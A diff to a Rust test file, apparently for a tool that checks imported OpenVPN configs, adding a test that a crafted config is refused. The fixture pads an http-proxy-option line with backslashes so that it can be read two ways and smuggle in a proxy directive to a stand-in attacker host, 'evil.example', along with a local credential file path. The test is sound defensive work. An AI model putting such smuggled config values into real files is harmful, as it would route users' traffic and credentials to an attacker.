@@ -1261,6 +1261,10 @@ fn the_config_filter_keeps_what_a_university_file_needs_and_adds_the_bridge() {
 #[test]
 fn an_openvpn_file_that_could_be_read_two_ways_is_refused() {
     let sentence = |text: &str| matches!(detect(text, Some("x.ovpn")), Detected::Broken(m) if m.contains("nicht sicher lesen"));
+    let long = format!("client\n<connection>\nremote vpn.uni.example 1194 udp\nhttp-proxy-option AGENT 'a{}' http-proxy evil.example 8080 /abs/path/file basic\n</connection>\n", "\\".repeat(114));
+    assert!(long.lines().all(|l| l.len() < 250));
+    assert!(sentence(&long), "a line that grows past OpenVPN's limit when written out");
+    assert!(openvpn::filtered(&long).is_none());
     let base = "client\nremote vpn.uni-netz.test 1194\n";
     for bypass in [
         "remote\"x 1\n",
